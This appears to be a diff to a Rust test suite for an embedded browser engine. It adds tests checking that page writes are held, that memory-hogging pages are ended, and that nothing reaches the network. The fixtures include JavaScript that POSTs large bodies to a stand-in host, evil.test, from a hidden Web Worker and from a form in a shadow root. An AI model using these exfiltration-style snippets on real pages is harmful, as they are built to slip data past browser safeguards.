@@ -42,6 +42,9 @@ checks![
     nothing_grows_with_what_a_page_did,
     a_window_nobody_hears_of_is_closed,
     only_the_engine_calls_some_things,
+    a_page_that_takes_our_memory_is_ended,
+    a_large_form_in_a_root_of_the_text_is_not_sent,
+    what_the_app_needs_ends_no_page,
 ];
 
 const WRITES: Hold = Hold { visits: false, writes: true };
@@ -959,4 +962,80 @@ async fn a_tab_opens_while_the_last_one_goes(stage: Stage) {
     assert!(page_lives(&last).await);
     own.end().await;
     assert!(failed.is_empty(), "{failed:?}");
+}
+
+/// Past the script that keeps bodies small: a worker of the page has none.
+fn from_a_worker(size: usize) -> String {
+    let code = format!("fetch('http://evil.test/api?big', {{ method: 'POST', body: 'x'.repeat({size}), mode: 'no-cors' }})");
+    format!("{{ window.w = new Worker(URL.createObjectURL(new Blob([`{code}`]))); }}")
+}
+
+fn told(events: &mut unimux_browser::TabEvents) -> usize {
+    std::iter::from_fn(|| events.try_recv().ok()).filter(|event| matches!(event, TabEvent::TookTooMuch)).count()
+}
+
+/// One body so large that the browser fills our memory with it. The page goes, its request too, and nothing else does.
+async fn a_page_that_takes_our_memory_is_ended(stage: Stage) {
+    let (own, site) = ready(&stage);
+    let other = Page(own.engine.open_tab("t2").await.unwrap());
+    other.go("http://shop.test/blank").await;
+    let page = own.tab().await;
+    page.go("http://evil.test/blank").await;
+    page.0.hold(WRITES).await.unwrap();
+    pause(2500).await;
+    let mut events = page.0.events();
+    let (before, meter) = (memory(), Meter::start());
+    tries(&page, &from_a_worker(20_000_000)).await;
+    pause(6000).await;
+    println!("  before {} MB, most {} MB, then {} MB", before / MB, meter.most.load(SeqCst) / MB, memory() / MB);
+    assert_eq!(told(&mut events), 1);
+    assert!(meter.most.load(SeqCst) < before + 330 * MB, "ended before its text was read");
+    assert!(page.0.state().failed.is_some());
+    assert!(memory() < before + 60 * MB, "it is given back");
+    assert!(page_lives(&other).await, "another chat goes on");
+    assert_eq!(site.count("big"), 0, "nothing went out");
+    // The tab can open a page again, and holds as before.
+    page.go("http://shop.test/blank").await;
+    assert!(page_lives(&page).await);
+    own.end().await;
+}
+
+/// A root that is written in the page and made by no script: what is in there is watched once a script asks for it.
+async fn a_large_form_in_a_root_of_the_text_is_not_sent(stage: Stage) {
+    let (own, site) = ready(&stage);
+    let form = "<form method=post action=/api?big><input name=x></form>";
+    site.page("/root", &format!("<!doctype html><div><template shadowrootmode=open>{form}</template></div>"));
+    let page = own.tab().await;
+    page.go("http://evil.test/root").await;
+    page.0.hold(WRITES).await.unwrap();
+    pause(2500).await;
+    let mut events = page.0.events();
+    let (before, meter) = (memory(), Meter::start());
+    let script = "{ const g = document.querySelector('div').shadowRoot.querySelector('form'); g.x.value = 'x'.repeat(2e7); g.requestSubmit(); }";
+    drop(page.0.cdp().call("", "Runtime.evaluate", json!({ "expression": script, "userGesture": true })));
+    pause(5000).await;
+    let most = meter.most.load(SeqCst);
+    println!("  before {} MB, most {} MB", before / MB, most / MB);
+    assert!(most < before + 100 * MB && told(&mut events) == 0 && page_lives(&page).await);
+    assert_eq!(site.count("big"), 0);
+    own.end().await;
+}
+
+/// The app itself takes a lot at once, and a page sends something small just then: it is held as always.
+async fn what_the_app_needs_ends_no_page(stage: Stage) {
+    let (own, _site) = ready(&stage);
+    let page = own.tab().await;
+    page.go("http://evil.test/blank").await;
+    page.0.hold(WRITES).await.unwrap();
+    pause(2500).await;
+    let mut events = page.0.events();
+    let _meter = Meter::start();
+    let own_need = vec![1_u8; 220 * MB];
+    tries(&page, "void fetch('/api?small', { method: 'POST', body: 'x' }).catch(() => {})").await;
+    let is_held = next(&mut events, |event| matches!(event, TabEvent::Held { .. }).then_some(())).await.is_some();
+    assert!(own_need.iter().step_by(4096).all(|one| *one == 1));
+    drop(own_need);
+    assert!(is_held && page_lives(&page).await);
+    assert_eq!(told(&mut events), 0);
+    own.end().await;
 }
